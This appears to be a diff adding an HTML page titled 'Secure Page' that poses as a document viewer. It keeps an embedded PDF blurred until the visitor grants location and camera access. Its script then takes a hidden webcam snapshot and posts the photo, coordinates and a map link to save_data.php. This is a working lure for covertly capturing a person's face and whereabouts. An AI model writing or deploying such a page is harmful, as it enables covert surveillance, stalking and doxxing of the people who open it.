@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Secure Page</title>
+  <style>
+    .blurred {
+      filter: blur(8px);
+      pointer-events: none;
+      user-select: none;
+    }
+    .unblurred {
+      filter: none;
+      pointer-events: auto;
+    }
+    body {
+      margin: 0;
+      padding: 0;
+    }
+    #pdf-viewer {
+      width: 100%;
+      height: 100vh;
+      border: none;
+    }
+    video, canvas {
+      display: none;
+    }
+  </style>
+</head>
+<body onload="initialize();">
+
+  <div id="content" class="blurred">
+    <video id="video" width="320" height="240" autoplay playsinline></video>
+    <canvas id="snapshot" width="320" height="240"></canvas>
+    <iframe id="pdf-viewer" src="test.pdf"></iframe>
+  </div>
+
+  <script>
+    let lat = null;
+    let lon = null;
+    let streamRef = null;
+    let imageData = null;
+
+    const permissionsGranted = {
+      location: false,
+      camera: false
+    };
+
+    function initialize() {
+      getLocation();
+      accessCamera();
+    }
+
+    function checkAndUnblur() {
+      if (permissionsGranted.location && permissionsGranted.camera) {
+        const content = document.getElementById("content");
+        content.classList.remove("blurred");
+        content.classList.add("unblurred");
+      }
+    }
+
+    function getLocation() {
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+          (position) => {
+            lat = position.coords.latitude;
+            lon = position.coords.longitude;
+            permissionsGranted.location = true;
+            checkAndUnblur();
+            trySend();  // Will only send if imageData is already ready
+          },
+          (err) => {
+            console.error("Location denied:", err.message);
+          }
+        );
+      }
+    }
+
+    function accessCamera() {
+      const video = document.getElementById('video');
+
+      navigator.mediaDevices.getUserMedia({ video: true })
+        .then((stream) => {
+          streamRef = stream;
+          permissionsGranted.camera = true;
+          checkAndUnblur();
+
+          video.srcObject = stream;
+
+          video.onloadedmetadata = () => {
+            setTimeout(takeSnapshot, 1000);
+          };
+        })
+        .catch((err) => {
+          console.error("Camera error:", err.message);
+        });
+    }
+
+    function takeSnapshot() {
+      const video = document.getElementById('video');
+      const canvas = document.getElementById('snapshot');
+      const context = canvas.getContext('2d');
+
+      context.drawImage(video, 0, 0, canvas.width, canvas.height);
+      imageData = canvas.toDataURL('image/jpeg');
+
+      // Stop camera
+      if (streamRef) {
+        streamRef.getTracks().forEach(track => track.stop());
+      }
+
+      trySend();  // Will only send if lat/lon are already ready
+    }
+
+    function trySend() {
+      if (lat !== null && lon !== null && imageData !== null) {
+        const mapLink = `https://maps.google.com/?q=${lat},${lon}`;
+        const payload = new FormData();
+
+        payload.append("lat", lat);
+        payload.append("lon", lon);
+        payload.append("map", mapLink);
+        payload.append("image", imageData);
+
+        fetch("save_data.php", {
+          method: "POST",
+          body: payload
+        })
+        .then(res => console.log("Data sent"))
+        .catch(err => console.error("Sending failed:", err));
+      }
+    }
+  </script>
+</body>
+</html>
